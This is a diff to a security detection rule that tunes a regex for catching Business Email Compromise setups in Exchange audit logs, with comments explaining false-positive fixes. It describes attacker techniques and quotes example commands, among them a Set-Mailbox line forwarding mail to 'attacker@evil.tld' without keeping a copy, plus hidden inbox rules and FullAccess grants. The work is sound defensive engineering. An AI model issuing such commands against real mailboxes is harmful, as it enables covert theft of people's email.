@@ -1672,7 +1672,38 @@ export const RULES_PACK10: SeedRule[] = [
       // MarkAsRead, and the folders a hidden rule files mail into. A fourth, matching
       // subject keywords, was dropped to stay inside the 500-char shape cap -- it was
       // the only one that could fire on a rule which neither forwards nor hides.
-      { field: "message", operator: "regex", value: "(?i)(New-InboxRule|Set-InboxRule|UpdateInboxRules|New-TransportRule)[^\\n]{0,120}(ForwardTo|ForwardAsAttachmentTo|RedirectTo|DeleteMessage|MarkAsRead[^\\n]{0,16}true|MoveToFolder[^\\n]{0,24}(RSS|Archive|Deleted|Junk|Notes|Conversation))|Set-Mailbox[^\\n]{0,80}(ForwardingSmtpAddress|DeliverToMailboxAndForward)|(Add-MailboxPermission|Add-RecipientPermission)[^\\n]{0,60}(SendAs|FullAccess)|(lookalike|homoglyph|typosquat)[^\\n]{0,30}domain|\\bBEC\\b[^\\n]{0,24}(setup|domain|invoice|payroll[\\s_-]?divert)" },
+      // THE FORWARDING DESTINATION HAS MOVED OUT, and the reason is a measured
+      // false positive rather than tidiness: `ForwardTo` and
+      // `ForwardingSmtpAddress` matched here with no test of where the mail
+      // goes, so an employee forwarding their own mail to a colleague raised a
+      // CRITICAL named "Business Email Compromise Setup" against them.
+      // `Email Forwarding Rule Created to External Domain` compares the actor's
+      // domain with the destination's and owns that case alone now.
+      //
+      // What stays is this rule's own half of the technique and it is the
+      // stronger half: the rule that HIDES ITSELF. A mailbox rule named `.`
+      // that deletes what it forwards, or files it into RSS Feeds and marks it
+      // read, is not a filing preference — it is somebody arranging not to be
+      // noticed. So are SendAs and FullAccess on another person's mailbox.
+      // Measured: the attack line still fires here on `DeleteMessage=True`,
+      // while the plain external forward now raises exactly one alert.
+      //
+      // The permission window widened 60 → 120 characters: the composed message
+      // is `Add-MailboxPermission by attacker@corp Identity=ceo@corp
+      // AccessRights=FullAccess`, and 60 fell two characters short of the
+      // evidence. It had never been exercised on a real line.
+      // ONE BRANCH CAME BACK, and the efficacy suite is why. A raw Exchange
+      // audit line — `Set-Mailbox jdoe -ForwardingSmtpAddress attacker@evil.tld
+      // -DeliverToMailboxAndForward $false` — names no actor, so the rule above
+      // has no domain to compare the destination against and correctly cannot
+      // judge it. But the record states a second fact that needs no comparison:
+      // the mailbox owner keeps NO COPY. Forwarding you cannot see in your own
+      // mailbox is hiding, which is this rule's half, so it is read here.
+      //
+      // A line carrying both facts raises both rules. That is two pieces of
+      // evidence about one event — it went somewhere foreign, and it was hidden
+      // — not two copies of one, and the pair is what a responder wants to see.
+      { field: "message", operator: "regex", value: "(?i)(New-InboxRule|Set-InboxRule|UpdateInboxRules|New-TransportRule)[^\\n]{0,120}(DeleteMessage|MarkAsRead[^\\n]{0,16}true|MoveToFolder[^\\n]{0,24}(RSS|Archive|Deleted|Junk|Notes|Conversation))|Set-Mailbox[^\\n]{0,120}DeliverToMailboxAndForward[\\s=]{1,3}\\$?(false|0)\\b|(Add-MailboxPermission|Add-RecipientPermission)[^\\n]{0,120}(SendAs|FullAccess)|(lookalike|homoglyph|typosquat)[^\\n]{0,30}domain|\\bBEC\\b[^\\n]{0,24}(setup|domain|invoice|payroll[\\s_-]?divert)" },
     ],
     ruleLogic: { threshold: 1 },
     timeWindowMinutes: 5,
